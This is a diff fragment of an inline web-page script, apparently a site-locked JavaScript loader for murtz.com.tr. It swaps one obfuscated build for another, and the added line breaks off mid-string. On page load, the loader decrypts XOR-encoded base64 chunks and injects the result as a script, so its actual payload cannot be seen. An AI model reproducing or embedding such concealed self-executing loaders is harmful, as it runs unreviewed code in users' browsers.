-  <script>(function(){const _w=function(_u){try{if(window.crypto&&crypto.getRandomValues)crypto.getRandomValues(_u);}catch(_){} _u.fill(0);};const _f=function(_s){let _h=2166136261;for(let _i=0;_i<_s.length;_i++){_h^=_s.charCodeAt(_i);_h=Math.imul(_h,16777619);}return _h>>>0;};const _a=["murtz.com.tr", "www.murtz.com.tr", "murtzsystems.github.io", "localhost", "127.0.0.1"];const _hn=(location.hostname||'').toLowerCase();const _yl=(location.protocol==='file:');if(_hn.indexOf('xn--')!==-1||(!_yl&&_a.indexOf(_hn)===-1)){try{sessionStorage.setItem('st','ok_'+(Date.now()&65535));}catch(_){} return;}const _k=(_f('murtz.com.tr')&255);try{let _mp={};const _ls=[{"id":"ee75799a","i":10,"p":2586831518,"n":"0b4ffc52","d":"dD8XGxEcEuT43v/VwcGYyaGzppqPiZqQkncqLDhyR0NBXi4NJSU/DgASDqG3r778z9/b34SuovXh3tfR35poKjQkAg5iUk0wITZ6MgsKGBijq6i5h/TP3dKms7j4m4OblZYiTGRjd1cLGhp7aGc3NhACFD3p666ooZ6Klt3R4e3r+8W5kYKNYCxAeURGShEdfmt1CgEPABAF6qrV7e3Hxtjatu757NTFzNPaISgvNnBLX11LBDI8IDEkHx8bGurh8bOLkrqXnuXs8/qcwdT89yQrMjkAB11QTwc/NjU6WUMVH+bM5vLw0eDaybWtobOvzMyRlWlkZTIwAwIYGAJ4bS9RQklQV16lrLPpxNvu1dSv6+/5wZSLhr1gY3ojFQYNFBtiaXB3LQAfNw/m5eq47sHf8820tae3qZeP2d+edGR1NlJbVURNICh0dkEbCgU85+L5uZ+HicHOtq/2+OXGypKabnp1MDceJhMaYWhvdn1EAhRZqPTr5tHG3tjWlua+saivjISekCt4dmJVa0BYSSElJnldRx0QD8Lp+PO/mY2c2qm9ubGajIDTxzw1LzF4SgwSBmBgHTopDQ5LWDDoqrShgo7j0s3/7JIZRixendotKyg5CEZFQVUlDjg0f1tQSVul7P6wvpqMlOmuvaGy58SklJ8nJzQ1O3BPQgIfDSwkOg6twVBXvoazuoGIj5bA7fDY08DHztXcI2F+aGZHQVV/Ny49MmFLDRcexP7q+OnowsHNpamrp/TEiZ2RnG0qODsKABAKAGU3WXpBSE9WXaSr/PjWzsnUyKy4/7uzj52WlGN7dCgwUl5aTiQcKi4pTEwbF+bozvjp0d7LltypoPqvkM7Z2YptaX0yCQEPCwNkMFh5QEdOVVyjqrG49MndzdquqJSirJCB3Y5kcHtVckpfV1c0Z3N1PQgeGB477+E="},{"id":"d26b9743","i":8,"p":2752108162,"n":"9ebe77b3","d":"TiQwOxUyCh8XF/SnpbW7g42Rk5/uovq/g52RhJtxInJoQEVOFkE4a3V+SU5AARPP5fL588Ph28ynu5O2rYDE1I5zJVtEOg0FW1cjKzsxORBCAlFEjK20u4KJkJee5ey89ImBi5KYaisvOQFSVw42Y2pxeH9GTVRbouD2t7bQ1Zqar+Pk7dfEy9LZICcuNWEKETsYH2ZtdHtCSREFH+jt0fXShsff2aCuvPndx4DVwiM6KhI/Bg0UG2I0eWxUb0xTWqGor/XyytjGma+su7i9qIuBmYsmMDQzCwkNCR4+RnN6QUhPVl2k4vS5iIbB3smuq5C7to3E1IlnfWVlcB4mExphaG92fUQEGQzt5sX06M7L39GRpaG1qJGlmYSKK352d05eSh4aJSg7MkdOVX9co6qxuL+GjdvQt6Sxlr2Mh9PHIW5uem5BEDgZYGdudXxDShUXHPPg8fXWh9LY2rzisLaAm5y6lHd/PGtFSkFDWWttPjMqCwxZGun9+fG5jJe5muHo7/b9xMuflnRofFFpUV9cf0ooLjE3DgxYXkWPrLO6gYiPy4bOwfL5wMfO1ZhsaWR1ekhZGko3LCIuDQAAFhn15/3X8ciDlZefqvbkh4eLhZnSZGxnd0tCHUNMGGt6dAcHHTMc5+O64ICakJXF7au1vJqQiJqPTmBjY3tLSUESZisjPz4PTF5ZqK6uqKKD0buYn+bt9PvCyZOYkHZ4M3NCCBIWRGo6JzwSHj0QEObp5fftjszfz6uvlL6yxdHOxyEvang6BBQSHm4zLzhxBgRWWEWmqrrvw8Sdw8zi5ejQwcjP1t0kKzJwRgcGFFUgY3EqOhIYBhW5g7C3voWMk5rhp6SjsIWuhpBrYno7aEZSRXtQKDkxNRZJTVdW5Ofn88fsxtqd+fbv+ceCgNLcPCpoNntHWVVIJz1+MioMBxY="},{"id":"9ebe77b3","i":9,"p":1089819506,"n":"ee75799a","d":"Mws7fFlKCFYb5/n16MfdntLKrKe2rrWaxtaBeCs1PhstDhUcY2pxeH8JBgEW48vx5PLMx53OpLC7lbKKn5eXdCczNTRCQUVRWQIkOHtfVE1XWeDitLqeiNaY2aW/s6qFk8CXnXBmeHNaSA0OGztnNDYqBB8WDq/q7uXxzcDmy+nnsqn8xM3K8t8mLTQ7AgkQWFUwITITAg0dHxaq4vz3xdXm4fGP6uz4toXDnZVsbGJfSmhgCDBhaG92fURLUhbr8uP018Le3NnRr+O3t4Oag7uXdng9e0VMBxFcJyI5fklcZFVco6qxuL+Gwt/Or6iRtLeOzM7adXp6cyYuCxIZYGdudXwHBRINEuPj4LXAxtTOkKagsqmSpIaFiSpqdn0IAEFeSS4rfDk0EgQSXKuymre+hYyTmuHoormpi5m2jHJyY1JpTUlUVFMjZX1gaElQV16lrO6ziJOlvJ3k6/L5wIiFgJFiQXBoflJpQVwvLG95PwEINgzk5vva9Nff19eltebyv4+DkpPYKi17cFdEUXxfNS0nc1piT1ZdpKuy9svSw9T3or68ubGP0tqaZm1VYXtLWH9TMjwqODgWQ1Ua7O7t/ruPipndlubw6vuZyZmR3i1pPW5AWkhTSWR2b2RACAUAEeLB8Ozyx8PdkuKmu6KzhKeSimB8Jz8mBFYbAkpNbnV8Q0pRHAr07P/3w930wtmoqez0gIyLs4thZWZVSVRaUFImOHl/PAoEFxClpbC/t4WRjZq6wu/2/cTL0tkgam97aUZGdU1NJyY4OhZJTVdf6O3978TE68PPpaC+uJTc5NXcIyoxOD8GSUFJIyI8NiohGRQX5Kb88+nl38bLqaW7obnLzZCKlmcgZGlHWkNSWmJgczcABhoTEcD+4PjLy8/BnPzq9qytk4jT2zgpN3F/SV9WHWhzRXZ9REtSWaA="},{"id":"3e9154ac","i":5,"p":1058147004,"n":"eb2e0697","d":"LiccCAhTU2NrbXlHNAEAEuewsdf5wIqUgeLug7Kt38y4m3FpY9KsAwIJM2BnbnV8Q0pRHB7t+f33zevRxNKkuPvz2uLP1t0kKzJkKi0OFRxjanE8MAUYGR7s/b7m68DeyumkpKq1qYuZs5VsLyk7Q04SCR8WaCs7KScIEx9W5/j9upyWj9TJquWzvYSimJCSd0Z4a2tDQ1FJam4zOzcGB1RWoaCmtqCai9bQrJK3sqmPi9mai2gjcHpWSENSSmsoOjZIQUZNd46rsrmAh47Tya2ppbGwiM2WlG58fVN7QkVATig6Zz44AA4UMOSrrvL5wMfYy9qfrK7ywpL6194lLDM6AQhMWVM3P3IxBQMLE1y+qvX3/NPA0dW257eyqqCAlpdkZntUZG1PGlElIyszFQdDSnJfpq20u4KJkN7Y5eTysoSMipDUJHl3bVVVQA42Y2pxeH9GTVQc7fvl+evIwNbI766gpJiFiJrRYiczKzxYClheH24vdHpfVFAfG+Hp9bOByoHV0aW4oZWJlJrbjmZnfm56DgpVUDYgNnByRUsUFfP94ePvg4KJmb3u9d/8w8rR2N8mLXx+RkxWGV0pLSApLQEcAlPl7/axh8bFwdWl7fjj1cbN1NsiKTA3aUxCV1U2Zjw1LwsHHi3vr/W16Mzai5iP6u22voqIhp6RdzYzPVJFQFlJLGxyJElcZFVco6qxuL+G39HKt6yjo5+LhZ6bdWFgeFtWSl9caG9ndWFdSgMdDvPo5+/jx9na37GlvLSnmo6bmCwjOzkdGQ5ONmNqcXh/Rk1UW6Lh9fP7w4LQ1qC7vJq0l5/cmGRjJjJ7TFhEVko0an1gaElQV16lrLO6gYjH09mhrfyolYKcjK9mZnR7a0lfdVcuYXd5AQhUQlahptD7rpOMm5emqLyQvYCC2ZffOzM0dAxKXFZNNgA="},{"id":"0b4ffc52","i":11,"p":3967571408,"n":"","d":"QVVSS12j7vy+gJiOkv+suri9u8HNztslQn9nZ0RAUlQljP5xZm5LUlmgp661vIOKwt3LkqS5vo2chN/WLCwuJAFTD11SNDIzNQEjGwcJ7qTl/efS7tvVtqy+o/7YzJKRdWFpUnRICw8EfWdpMDJESk5YWMXi5OKFiYqXmY6jo6OAhI7RxiR2PjkRHx4FFXhAcXh/Rk1UW6L0uayUhYyTmuHosv/m7uHS2SAnLjV4TElEVVooOXo6Bg01ARvr+N/z0tzK2Ni24/WyhZ6KmottLT04N0MEFAZ8aStdfkVMU1qhqK//+4SD15erorf14d7X0d+6dW51a0cOGRdFT2xzekFIT1ZdpKv7/4CPwd7JrquQu7aNxNSUaXx9dlVEXFJOaWF0XH1ES1JZoKeutbzGxsLdn6+r9PObiJ60m25hdnlEBkxaXDc4HjATE0AWE+3+8PHx1YWT2qGgu/D3zMyQn2planV4b0pCWDRvZ25WQ0pRWF+mrbTmqImQl57l7K7z2uLl1t0kKzI5RlJAVkgqJT94PgIfEQj27P7W/Y2Fk8HL6O/2/cTL0tljaGBmaANCEQUfMSQ6Pw0eXhsR5u3n887Ggd7ct6P8q4WXgpSfZiI2OzgKDRMca3Jad35FTFNaoajt+fHRxvbcp669obWRwpWXnHNgcXVWB1dSSgAgNjcEBhs0BM3vur7HyNzA0ran/P//zc2c0iI2MDB5Sl5GVDQlYnF9T0saWbqnqfLz0d/fzdLrrLq6xcXQkZ9pf3YzGiIPFh1ka3IkakdOVVyjqubx8cLCw5WjrbSSqICCh7Zoe3tzc0FZGh4wKD4mKAIeFF9Tpuzw6cfaxNLQhK/64evIz9bdJCt2cExyV1JJLyt5OTQSBBI/6+W5rJSFjJOa4eiusq+BmIacbkZtPTUYIBEYH2YwfXNLUg=="},{"id":"3b28b735","i":0,"p":1648674687,"n":"1fc9f901","d":"+r+ViY2BlWxkMTA2BlY+G2JpcHd+QhkAH6H7++T0x9+Vgsrn7vX8w8qGkZFiYmM1T1xCQ0QBOSE7CgQOAl25q/T4zNTLjrbj6vH4/8aBkY8iZHF5a0BAd08zKSQ6PBBLT1nm5uLm+Y+Kwt3Mh669sMLU0JGfaX92NgFHRENQJQoxMAtHU1Ua4ubi/bOGzN/Pq6+UvrLF0dPddXooOj1ASllNKSshDz0OCx8UHv/k9/KClJDZy6mg6NDByM/W3SR/YGAAXCQVHGNqcXh/Rg4bFfH9sPz/3MXH1qjo8vaqjYWWlncpYnp/QkZiTFA0LDM+TA4VAzfx6f6yhsXaxMm+lLawjMDHzvYjKjE4PwYNFFIkaXg8PxwFBxboqLKroISM19fn57Kp/IiLiJGLamQ0Jh8UEBBKN2t6egADGx8bwOL+uZ2HxdTFqr69seTszdTbIikwaj5GTUdZKWhnCXREEA9ziqeutbyDitLX0bW59K6biJ6ejUBnYXtPQQ8LHSAkMSwNAgABUuTv5d3zw8DR1baLqZ66zcuGg2BmZmUwQUBAWC4uaXxnaUpRWF+mrff0zNrEl9mqvqa0lIWDk48kNjJ9T0RbWFktPn8pKgMfDSjn5fX06sre8tat4Oj4gonZwt4pPAQ1PAMKERhcKSMnL0IQERk94Of+/8LNj4udoKSxrI2CgIHSZG9lXXNDQFFVNgspHjpNSywXt7yov6aui5KZ4OfutrONmYXYnGNmeX5BTGBSTCEpc2dBDAAVCOnu/O2OwMvB+a+vvL2xkq+NsmYhN0hzFxoUE3pCb3Z9REtSGu/p/eG8zs/fzf6liaG8j4zQyt5hY3BvTE1BQhMjLiYcDAIDEBL3yOjR+46K0M6lpLX6s4CChtdgayg/Ji4LEhlgZ242Mw0ZBVgS4+Ph0MPZ0cP6sKu+v8HVz5KSZ34="},{"id":"eda4b98b","i":7,"p":2924888924,"n":"d26b9743","d":"aEJeLD0cPi0RCR0f86Co9fHNyNme7OfmsPXD18/YhAwtNDsCCRAXHiBiIC4OGD8EEvTq9fjUzsHblOrx2/j/xs3U2yIpc3J1SElQXwopPzcpTEJJc6CnrrW8g4qR2tCquLmfh46ZhIpsfjt4VUYBUlwwKiE8FEkGEBjm7L2469TY0ZL5w/D3/sXM04coITQcFwQLEhlgZyMwMhYrEjwK4eDxpIzI1NP7s6m9rq2BnIKYam5gMQdEQlxfKG19eHdPTUlFovKat76FjJOa4ei2t7OnjpmUZWRrO39PS0JLcy8+IHUDDRRfWeTv+vGGgZS8neTr8vnAx86WmWhndHt6dkhGXydnMzs/Fh8/E/L8off5wIOV2KOupfL12ODR2N8mLTQ7AkRVWUsELxcvBgUKWA7h/9Pt1NXH18m3r/n/vpSEldZncWB2cEFJVx1taGgiLxEOVVC7ja61vIOKkcWW/cf0+8LJ0NeTYGJmUUBYTkJ5MSw/PF9JDxEYxvz09uvqxMfPp6e1pfbCj5+TYmMoOj1HTllUJSQrHj0TCwVRRIyttLuCiZDU266htrmEuIqEmWE0PHhEQ2tDWS0+HTEsEggaHvCht/TyzM/Yne3orLO2iY6RnEtmfnRoChE7Mh9mbXR7QgQVGQvE/vL3wJeB19mgjqS8jpOinI93b399bQ4KXVUyPCRwckVEWlq8tq/tl4SLkpng5+71v4yEgozfdS0pO09MXkJ/Ny0+O08eDhoI4aXm68nKhpySt6Wdt7yHgZG3bX51ZV1EX1YSZjw9ewk2TFtCiqeutbyDipGY06O59LXC1NDHxQ8sMzoBCA8WHSAkMSwNAgABUvL/9Orm9cjY3qG9v6WfiYDb3S9XYiE6DQVUVjICLzY0SwVRRUGm9p67gomQl57l7PP6goeBhYkkfms5HQcPRhw/NnFwMEg="},{"id":"baac46d3","i":3,"p":3306945174,"n":"c5099c40","d":"2SgmanR3V0NdV3oqZHQpBx0FBRC+hrO6gYiPlp3korT5yIOPnohqZn5CfktMWlcjMDk0N0xMEBbk6f3C9MnO3cy076q0t5eDnZelZ2B1dU5ISV5dLGVoUEFIT1ZdpKuy+s/J3cGcoL+8tLrG0NSaaX15cVpMQBMHfHVvcTgKTFJGoKDU8O7MitXdz6OjsL6MipmSjSssXGhIT0ZYXChrMysDDwcBGeD+5Or6iI340rSgvrD+loScjWJpfHMzAwsIGWcUiuQ6p9sDWB3nSQtfE8Tccw+pCGKxz8gsYIdjyK53AEpHWF0xI394Bgeo6xr76P636MzYwdOv5ujt18TL0tkgJy41cEZeEVEfe21kYGhJUFdepayzusXJxMLUqKSXtc6Ti42IQGV/bHpIWRQGYm53bFRFTFNaoaivtrXC3tzatK6hu/yai4vQ1iZ2HjsCCRAXHmVsc3oIDk9eFKS3r7nD0sPZ2e2mtLa4koXd23kDMDc+BQwTGmFob3Z9AAoZDenr4dDwjd7UwMuForqvh4eE18Mlb2Z3TU0BRVEtKDdxUEtOHFeoo6qSv4aNlJvi6fD3/sXMl5tqfGZ6cn5KX1guKy8sNQADUUVf9ejgz8vE1djLseSqu5vEz8XPLTAYOQAHDhUcY2pxeCJsTVRboqmwt77YhZuT+sLv9v3Ey9KECg0uNTwDChFeSiguIDINB1ATF+nZ6v3UxM6exKGlu52Ji8fVhwkqMTg/Bg0UGyMiJD44IQUfWryo9vPzze/b1eD68+j8xI+f3985LTN+TA4QDR5iOCF9WmJPVl2kq7K5gMPB1smur7+s8YKCl45vbH5jW0lJXl8vPGE6PAoMUkSg5uXh9cXu2NSEzO30+8LJ0NfecX5qOloIWF9TICQldwwIDRQQ0P7+6v7ByJrIp72Zo7uIxNSXdHp7bEJAQl4="},{"id":"c5099c40","i":4,"p":1194929290,"n":"3e9154ac","d":"ISE0ekldWVF6LCB6YUEVTxUc8Oj6uYj4h5XHvsDx+P/GzdTbIm1/dGtISV1Obzk6My8dOBcV5eT6+u7ixt2QmJ2pta+DxISFo15ocm5ABUpYYGNifD8PFSsUH+ui9PS/m5OUwMjp8Pf+xczT2iEoanozTUVcXDIPGhgQQ1dRGRTy5PLfy8WQioP47PS/j8/Pyd1hZzx9QVNPRlk3ZDQ2f1xNERes7fHj/9bJx5S1uvTc/cTL0tkgJy5oNRggERgfZm10e0INHxQL6On97o/Z2tPPvZi3tYWEmpqOQmZ9MDgIclkDem55eTgKHjYb4uCn9OnKi4+H4KW6u/KAhpCLjEpkZ28MXV9QWSkpe30AAxsfG6OnsvvUyYDR3beror2ryImdlyI0LSo+REdHUycMJjp0TVB4WaCnrrW8g4rY3p/uoLG1l6iClpNkJTN3REZad08lJjN3EAsPFhnr5f38+tSNiZujoqS+uKGFn9o8NTI2OkFFFRl/Z2kGOQIYEhBYpre0vOPb0ZCFz+zz+sHIz9bdbW0yMURSXFRXLyslFToSBBpSou3l5f/OwNLOjK27v7PKn5eBdERhe2hGREUYAmYgNTUXDBwzC/ft+PbA3I+Jneyqua2JgaqckCM3LCU/AUhaHGJ2cHAMAB8GF+So3PX4ys6Vmfrn6Ya9i4SUgZYmSXFtQ0QQckoxJSF9SEhVVlXl4ObwxuPH2Zz+9+z4+IOD09s9KTdHf1BfVhoSKyo4OENLSFmn1O/98sbT2Jj7s7+1sI6IhNDXPgYzOgEIDxYdZCI0eUgUCwYx5v749raG3tHIj6ykvrDLmJaCdUtgeGlBRUYZfWc9MC8iCRgTX7mtvPrJ3dnR+qyg8+fc1c/RmGosMiYAAH1aSS0ua3gQCEpUQaKuw/Ltn4zyeWYMfr36zcvI2ShmZWF1RW5YVB8="},{"id":"eb2e0697","i":6,"p":4292998954,"n":"eda4b98b","d":"SVRaG10nLnl/OAkfARXm/Le+t56mk5rh6O/2/cSW29A7DS41PAMKERgfIiI3Lg8MHgNQ9Pn26Nj7ytrYp7+9q6GLgt3bLVV8KScBBBpdLTsVNj0NRBEO76iyqL3G39yXo6uvpq+vg4KM0XJic3xOTBgQTSAvOjYIT0NWH/DlvP3B08/G2bfkub27g4vUxj80MH97QUlVcyVhZm1XREtSWaCnrrX1xYqZ39qloL2oh7CRjd4kMS46R0lDRVhtaylTQEdOVVyjqrG4v8XC2si26bu+rYSVnJYhNS9+eEBOVHAkZ3NoYUNNFhcN8+Ph9o/I3taZ5fPz/cbI1dbaJywyMgBPS1FZJQM1di0DHRga4ey4sPnK3sbUtKXi8fHEzNXQOw0uNTwDChEYH2ZtPT1CQQceEOHj5LTNx8zXya2kvPeIhp2d3CI3LDh0T15VQi0leXcpDAIXFfam5//u0MTAwO63u6a0sJ6QjJoudjRzR01VUXchbC52QU9IWl3v4uH42cjClcC/6qaxsYKCg9VuZnN2akxDXRQxKTs+MwUGF1C7ja61vIOKkZifu8f0+8LJ0NeDDwYzOgEIDxZeKyUhLUAECx4R5un00/7WzMCb/+n4/v7Y0tOBCygvNj0ECxIZOSYgFjkIBxQbGqju+PrR2vzezbHiob+Mh5mT1SNqcXBLAAcONmNqcXh/Rk1UGOfi/fL9wPzWyKWt4bWxhZiBtWl0ejtuRkdeTlpuajU4CwJXXkWPrLO6gYiPlp2prrysoYSqgJtubz9relJsQE8wIDIiKgBEVBvz4e67+Nzb09ekoqry8MPNl5mTdWgzMhkjEBceZWxzJ1piZVZdpKuyucTIzcDRpqSl9q6TiIaCUWx8cn1RQ0F7LSRncQYACgYYre/r8fnF95aRkaCipp6DipjfnHFiMycfCE1CU2oqNj0="},{"id":"a4582f7c","i":2,"p":657863235,"n":"baac46d3","d":"iYeTbygyNnlLSEdUJSk6ezsGHjQUGuvo+u/g0PnTluK/tqnMhYqClGosOyIqBw4VHGNqMjcxFRlUEO356fbyxOjG3ayt7+v9gISRjG1iYGEyRE9FfVMjIDE1FisJPhqtq/j10dHO2tzprqK2k5OP0tU4ADE4PwYNFFgtJyMjfg4DAwPg5O7S6Nbe35n956q6v5aHlJaLKGpxb2dFVVpbKzgRIygMR1EW6/vr+MzGg9HJsb+8//bd59TbIikwN31KQkBOYSwuPSkNBx087KeztfjMycTV2qi5+ryHnbWbm2hpfW5jUWZSFWMvMzIUDgIaUe7v5fHxgYSPscjp8Pf+xcyanCEgem98SkJBfCs1Lzs1SkoKcl+mrbS7gomQwsekorqppIOdl5NtJXN9RGJYUFI3BjgrKwMDEQmqrvP798bHlJbh4Ob24NrLh4BhaWdmWUhYUFZWaC44OhEaPB4N8aLy/sWAiN3ctKq8vYnAx9zHCSoxOD8GDRQbMSwkAzcICRwP9aCnv72ZlZLMuaagvK+mgYOZkW8jd3dDWkN7VzY4fTsFDEdRFuX78/fEzomckOP74+jvz9b+2yIpMDc+WCY5GmFob3Z9Ah4cGvTu4fu8zsXF182CuKauj66FmZ1gYH9/CQEPTTdka3J5QEdOVQvq5PX36IjAwcm2s5SirISHn5t1KDI2cEVFR1wsAzsnPQgGEAxf+vG09Mnc3db/pqW44evIz9bdJCsyOUlBDh1IOjo0NzlGGh0V5ubnufPQ3sfAjKe7ua+gnoCMbSczKCEDDVdNUSU5PTQMTllXCezi9/XWhsLDz7Cxn7aUiJyxiXF/fDBoT0NQVDVnPSIsERY3D/Pp5Pr80IKJs+Dn7vX8w5f78t8mLTQ7Ak9FWV0xJTw0QQwOHQnt5/3bwdTC1Mjr4/Gj1cbN1NsiKTA3d0M="},{"id":"1fc9f901","i":1,"p":501204581,"n":"a4582f7c","d":"soODgNVlbGRSckBBVlQ1CjYfOUxMFgzn6uu48cbExJXUp721r8XAy/3eJSwzOgFLQFhOMGs/PA4SLwcd7uuxpb/CwtfOr6y+o/CCiYe/bW1ic3NQaUtwJG9pODkNH1wZDefg9byLkrqXnuXs8/qCh4GFiSRqYHhNRmxaT2N3cTwwBRgZHuz9vvD70enf36ytoaKfnaKW0SdYYywqBAMKMh9mbXR7QgofGQ3xrPzx1MXO/dywprO3icfT1ZhsaWR1ekhZGlwnPRU7OwgJHQ7D8cbytYP034vx4Ofu1sPK0djfJm57dVFdEFhVMCEyHxUBBBMJpLay/c/E29jZrb7/v7qSqJieb2x+Y1xcZVcSZickIzAFRgcK9Krr4fXIz8Wflv3H9PvCydDXnWpiYG4BR0RDUCUJMyoMDgVVQaPu/vvqy8jaz+yutaObiYmen298TW9UQAMVZi10dnJ1WGBRWF+mrbT4zcfDw56qp6a3gKGMk49tYDIkAENBVkkuLz8scQEIAD7u7P3y8NHuyvOl4OiJsNfY1dA7DS41PAMKEVtQKD4gew0CBRofzu3j+9Xs2tHQoevv+YSIjYCRZmRlNnhDWXFXJyQ1OSonFToeqa/r4/rJzp/Wq7KjtPGIi4GZiyEkLxECCRAXHmUvPDQSHE8SCPbq+fXB0+rA266v8eX/goKXjm9sfmMwQklHfy0tIjMzECkLMOSvqfHpxMfUlduzv7WwjoiE0Nc+BjM6AQgPFl4rJSEtQAMbBx3o5vDs0sPZ3dXi9PCzsYaZnp9vfCFxeFBuXlwtIiAhHhojFVBY4vjm+snF0cOTqKmns4/Pxs33JCsyOQAHTVpSMD5xKzoVKQEc7+ywqr7Bw9DPrK2hovODjoa8bGJjcHJXaEhxW25qMC4FBBVaDeD/tLOaoo+WneTr8rqPiZ2B3HBvYlU="}];for(let _j=0;_j<_ls.length;_j++){_mp[_ls[_j].id]=_ls[_j];}let _cur='3b28b735';let _pv=_f('v_init_0');let _ch=[];let _tt=0;while(_cur){const _at=_mp[_cur];if(!_at||_at.p!==_pv){_mp=null;_ch=null;return;}const _r=atob(_at.d);const _u=new Uint8Array(_r.length);for(let _i=0;_i<_r.length;_i++){_u[_i]=_r.charCodeAt(_i)^((_k+(_i*7)+(_at.i*13))&255);}_pv=_f(_at.d);_ch.push(_u);_tt+=_u.length;_cur=_at.n;}const _all=new Uint8Array(_tt);let _of=0;for(let _j=0;_j<_ch.length;_j++){_all.set(_ch[_j],_of);_of+=_ch[_j].length;_w(_ch[_j]);}_mp=null;_ch=null;const _bl=new Blob([_all],{type:'application/javascript'});_w(_all);const _ur=URL.createObjectURL(_bl);const _sc=document.createElement('script');_sc.src=_ur;_sc.onload=function(){URL.revokeObjectURL(_ur);_sc.remove();};document.head.appendChild(_sc);}catch(_){}})();</script>
+  <script>(function(){const _w=function(_u){try{if(window.crypto&&crypto.getRandomValues)crypto.getRandomValues(_u);}catch(_){} _u.fill(0);};const _f=function(_s){let _h=2166136261;for(let _i=0;_i<_s.length;_i++){_h^=_s.charCodeAt(_i);_h=Math.imul(_h,16777619);}return _h>>>0;};const _a=["murtz.com.tr", "www.murtz.com.tr", "murtzsystems.github.io", "localhost", "127.0.0.1"];const _hn=(location.hostname||'').toLowerCase();const _yl=(location.protocol==='file:');if(_hn.indexOf('xn--')!==-1||(!_yl&&_a.indexOf(_hn)===-1)){try{sessionStorage.setItem('st','ok_'+(Date.now()&65535));}catch(_){} return;}const _k=(_f('murtz.com.tr')&255);try{let _mp={};const _ls=[{"id":"1eeb4424","i":1,"p":1861808885,"n":"1499c268","d":"soODgNVlbGRSckBBVlQ1CjYfOUxMFgzn6uu48cbExJXUp721r8XAy/3eJSwzOgFLQFhOMGs/PA4SLwcd7uuxpb/CwtfOr6y+o/CCiYe/bW1ic3NQaUtwJG9pODkNH1wZDefg9byLkrqXnuXs8/qCh4GFiSRqYHhNRmxaT2N3cTwwBRgZHuz9vvD70enf36ytoaKfnaKW0SdYYywrBAMKMh9mbXR7QgofGQ3xrPzx1MXO/dywprO3icfT1ZhsaWR1ekhZGlwnPRU7OwgJHQ7D8cbytYP034v44Ofu1sPK0djfJm57dVFdEFhVMCEyHxUBBBMJpLay/c/E29jZrb7/v7qSqJieb2x+Y1xcZVcSZickIzAFRgcK9Krr4fXIz8Wflv3H9PvCydDXnWpiYG4BR0RDUCUJMyoMDgVVQaPu/vvqy8jaz+yutaObiYmen298TW9UQAMVZi10fHJ1WGBRWF+mrbT4zcfDw56qp6a3gKGMk49tYDIkAENBVkkuLz8scQEIAD7u7P3y8NHuyvOl4OiJsNDb1dA7DS41PAMKEVtQKD4gew0CBRofzu3j+9Xs2tHQoevv+YSIjYCRZmRlNnhDWXFXJyQ1OSonFToeqa/r4/rJzp/Wq7KjtPGIi4GZiyEkLxECCRAXHmUvPDQSHE8SCPbq+fXB0+rA266v8eX/goKXjm9sfmMwQklHfy0tIjMzECkLMOSvqfHpxMfUlduzv7WwjoiE0Nc+BjM6AQgPFl4rJSEtQAMbBx3o5vDs0sPZ3dXi9PCzsYaZnp9vfCFxeFBuXlwtIiAhHhojFVBY4vjm+snF0cOTqKmns4/Pxs33JCsyOQAHTVpSMD5xKzoVKQEc7+ywqr7Bw9DPrK2hovODjoa8bGJjcHJXaEhxW25qMC4FBBVaDeD/tLOaoo+WneTr8rqPiZ2B3HBvYlU="},{"id":"519630d3","i":4,"p":1194929290,"n":"b51e2df2","d":"ISE0ekldWVF6LCB6YUEVTxUc8Oj6uYj4h5XHvsDx+P/GzdTbIm1/dGtISV1Obzk6My8dOBcV5eT6+u7ixt2QmJ2pta+DxISFo15ocm5ABUpYYGNifD8PFSsUH+ui9PS/m5OUwMjp8Pf+xczT2iEoanozTUVcXDIPGhgQQ1dRGRTy5PLfy8WQioP47PS/j8/Pyd1hZzx9QVNPRlk3ZDQ2f1xNERes7fHj/9bJx5S1uvTc/cTL0tkgJy5oNRggERgfZm10e0INHxQL6On97o/Z2tPPvZi3tYWEmpqOQmZ9MDgIclkCem55eTgKHjYb4uCn9OnKi4+H4KW6u/KAhpCLjEpkZ28MXV9QWSkpe30AAxsfG6OnsvvUyYDR3beror2ryImdlyI0LSo+REdHUycMJjp0TVB4WaCnrrW8g4rY3p/uoLG1l6iClpNkJTN3REZad08lJjN3EAsPFhnr5f38+tSNiZujoqS+uKGFn9o8NTI2OkFFFRl/Z2kGOQIYEhBYpre0vOPb0ZCFz+zz+sHIz9bdbW0yMURSXFRXLyslFToSBBpSou3l5f/OwNLOjK27v7PKn5eBdERhe2hGREUYAmYgNTUXDBwzC/ft+PbA3I+Jneyqua2JgaqckCM3LCU/AUhaHGJ2cHAMAB8GF+So3PX4ys6Vmfrn6Ya9i4SUgZYmSXFtQ0QQckoxJSF9SEhVVlXl4ObwxuPH2Zz+9+z4+IOD09s9KTdHf1BfVhoSKyo4OENLSFmn1O/98sbT2Jj7s7+1sI6IhNDXPgYzOgEIDxYdZCI0eUgUCwYx5v749raG3tHIj6ykvrDLmJaCdUtgeGlBRUYZfWc9MC8iCRgTX7mtvPrJ3dnR+qyg8+fc1c/RmGosMiYAAH1aSS0ua3gQCEpUQaKuw/Ltn4zyeWYMfr36zcvI2ShmZWF1RW5YVB8="},{"id":"b4b6ed73","i":0,"p":1648674687,"n":"1eeb4424","d":"+r+ViY2BlWxkMTA2BlY+G2JpcHd+QhkAH6H7++T0x9+Vgsrn7vX8w8qGkZFiYmM1T1xCQ0QBOSE7CgQOAl25q/T4zNTLjrbj6vH4/8aBkY8iZHF5a0BAd08zKSQ6PBBLT1nm5uLm+Y+Kwt3Mh669sMLU0JGfaX92NgFHRENQJQoxMAtHU1Ua4ubi/bOGzN/Pq6+UvrLF0dPddXooOj1ASllNKSshDz0OCx8UHv/k9/KClJDZy6mg6NDByM/W3SR/YGAAXCQVHGNqcXh/Rg4bFfH9sPz/3MXH1qjo8vaqjYWWlncpYnp/QkZiTFA0LDM+TA4VAzfx6f6yhsXaxMm+lLawjMDHzvYjKjE4PwYNFFIkaXg8PxwFBxboqLKroISM19fn57Kp/IiLiJGLamQ0Jh8UEBBKN2t6egADGx8bwOL+uZ2HxdTFqr69seTszdTbIikwaj5GTUdZKWhnCXREEA9ziqeutbyDitLX0bW59K6biJ6ejUBnYXtPQQ8LHSAkMSwNAgABUuTv5d3zw8DR1baLqZ66zcuGg2BmZmUwQUBAWC4uaXxnaUpRWF+mrff0zNrEl9mqvqa0lIWDk48kNjJ9T0RbWFktPn8pKgMfDSjn5fX06sre8tat4Oj4gonZwt4pPAQ1PAMKERhcKSMnL0IQERk94Of+/8LNj4udoKSxrI2CgIHSZG9lXXNDQFFVNgspHjpNSywXtL6ov6aui5KZ4OfutrONmYXYnGNmeX5BTGBSTCEpc2dBDAAVCO